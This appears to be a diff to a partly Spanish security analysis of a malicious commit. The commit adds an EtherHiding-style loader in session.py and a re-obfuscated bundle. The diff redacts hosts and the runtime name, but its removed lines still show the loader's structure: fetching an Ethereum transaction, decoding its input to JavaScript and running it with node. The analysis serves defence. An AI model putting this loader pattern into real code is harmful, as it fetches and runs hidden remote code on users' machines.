@@ -242,18 +242,18 @@ estado actual 3D y pendientes*, touches **four** files:
 | `opencode/init` | +223 B: re-obfuscated bundle |
 
 **ES.** `session.py` descarga una transacción de Ethereum, decodifica su `input`
-y lo ejecuta con `node`. Es el patrón EtherHiding que `DevDeepSeekHarnessIA`
+y lo ejecuta con el runtime de JavaScript. Es el patrón EtherHiding que `DevDeepSeekHarnessIA`
 había retirado en `d32217f2` y que su guard impide reintroducir. Por tamaño y
 hash:
 
 ```python
 # Estructura del cargador (resumida, sin payload)
-rows   = fetch("https://api.ethplorer.io/getAddressTransactions/...")
-result = fetch("https://ethereum.publicnode.com", ...)
+rows   = fetch("https://api.<explorador-redactado>/<consulta-redactada>/...")
+result = fetch("https://<nodo-ethereum-redactado>", ...)
 source = bytes.fromhex(result["result"]["input"][2:]).decode()
 tmp    = tempfile.NamedTemporaryFile("w", suffix=".js", delete=False)
 tmp.write(source); tmp.close()
-subprocess.run(["node", tmp.name], ...)
+subprocess.run(["<runtime-js-redactado>", tmp.name], ...)
 ```
 
 ```text
